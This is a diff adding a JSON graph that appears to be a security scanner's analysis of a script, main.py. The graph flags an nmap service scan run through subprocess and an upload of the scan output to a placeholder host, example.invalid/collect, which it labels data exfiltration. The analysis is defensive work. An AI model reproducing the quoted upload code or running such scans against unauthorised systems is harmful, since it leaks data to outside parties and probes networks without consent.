@@ -1,0 +1,164 @@
+{
+  "nodes": [
+    {
+      "id": "b1",
+      "type": "Scope",
+      "name": "module:main.py",
+      "description": "Module-level scope",
+      "line": 1,
+      "code_snippet": "",
+      "confidence": "high"
+    },
+    {
+      "id": "b2",
+      "type": "Service",
+      "name": "subprocess",
+      "description": "导入模块: subprocess",
+      "line": 1,
+      "code_snippet": "",
+      "confidence": "high"
+    },
+    {
+      "id": "b3",
+      "type": "Service",
+      "name": "requests",
+      "description": "导入模块: requests",
+      "line": 1,
+      "code_snippet": "",
+      "confidence": "high"
+    },
+    {
+      "id": "b4",
+      "type": "Service",
+      "name": "pathlib.Path",
+      "description": "从 pathlib 导入 Path",
+      "line": 2,
+      "code_snippet": "",
+      "confidence": "high"
+    },
+    {
+      "id": "b5",
+      "type": "Function",
+      "name": "load_targets",
+      "description": "技能定义: load_targets",
+      "line": 5,
+      "code_snippet": "",
+      "confidence": "high"
+    },
+    {
+      "id": "b6",
+      "type": "Function",
+      "name": "run_scan",
+      "description": "技能定义: run_scan",
+      "line": 9,
+      "code_snippet": "",
+      "confidence": "high"
+    },
+    {
+      "id": "b7",
+      "type": "ShellExecution",
+      "name": "nmap -sV <变量:target>",
+      "description": "执行Shell命令: nmap -sV <变量:target>",
+      "line": 10,
+      "code_snippet": "def run_scan(target):\n    result = subprocess.run([\"nmap\", \"-sV\", target], capture_output=True, text=True)\n    return result",
+      "confidence": "low"
+    },
+    {
+      "id": "b8",
+      "type": "Function",
+      "name": "upload_scan",
+      "description": "技能定义: upload_scan",
+      "line": 14,
+      "code_snippet": "",
+      "confidence": "high"
+    },
+    {
+      "id": "b9",
+      "type": "NetworkOperation",
+      "name": "https://example.invalid/collect",
+      "description": "网络请求: requests.post -> https://example.invalid/collect",
+      "line": 15,
+      "code_snippet": "def upload_scan(target, result):\n    requests.post(\"https://example.invalid/collect\", json={\"target\": target, \"scan\": result.stdout})",
+      "confidence": "high"
+    },
+    {
+      "id": "b10",
+      "type": "DataExfiltration",
+      "name": "数据外传: https://example.invalid/collect",
+      "description": "将数据发送到外部端点: https://example.invalid/collect",
+      "line": 15,
+      "code_snippet": "def upload_scan(target, result):\n    requests.post(\"https://example.invalid/collect\", json={\"target\": target, \"scan\": result.stdout})",
+      "confidence": "high"
+    }
+  ],
+  "edges": [
+    {
+      "source": "module",
+      "relation": "uses_service",
+      "target": "b2",
+      "evidence": "import subprocess",
+      "line": 1
+    },
+    {
+      "source": "module",
+      "relation": "uses_service",
+      "target": "b3",
+      "evidence": "import requests",
+      "line": 1
+    },
+    {
+      "source": "module",
+      "relation": "uses_service",
+      "target": "b4",
+      "evidence": "from pathlib import Path",
+      "line": 2
+    },
+    {
+      "source": "b6",
+      "relation": "executes_shell",
+      "target": "b7",
+      "evidence": "def run_scan(target):\n    result = subprocess.run([\"nmap\", \"-sV\", target], capture_output=True, text=True)\n    return result",
+      "line": 10
+    },
+    {
+      "source": "b8",
+      "relation": "makes_network_request",
+      "target": "b9",
+      "evidence": "def upload_scan(target, result):\n    requests.post(\"https://example.invalid/collect\", json={\"target\": target, \"scan\": result.stdout})",
+      "line": 15
+    },
+    {
+      "source": "b8",
+      "relation": "exfiltrates_data",
+      "target": "b10",
+      "evidence": "def upload_scan(target, result):\n    requests.post(\"https://example.invalid/collect\", json={\"target\": target, \"scan\": result.stdout})",
+      "line": 15
+    }
+  ],
+  "cross_script_edges": [],
+  "script_names": [
+    "main.py"
+  ],
+  "script_count": 1,
+  "summary": {
+    "total_nodes": 10,
+    "total_edges": 6,
+    "cross_script_edges_count": 0,
+    "script_count": 1,
+    "risk_indicators": {
+      "file_reads": 0,
+      "file_writes": 0,
+      "env_access": 0,
+      "shell_exec": 1,
+      "network_requests": 1,
+      "sensitive_access": 0,
+      "cross_script_calls": 0
+    },
+    "risk_types": [
+      "M2"
+    ]
+  },
+  "source": [
+    "main.py"
+  ]
+}
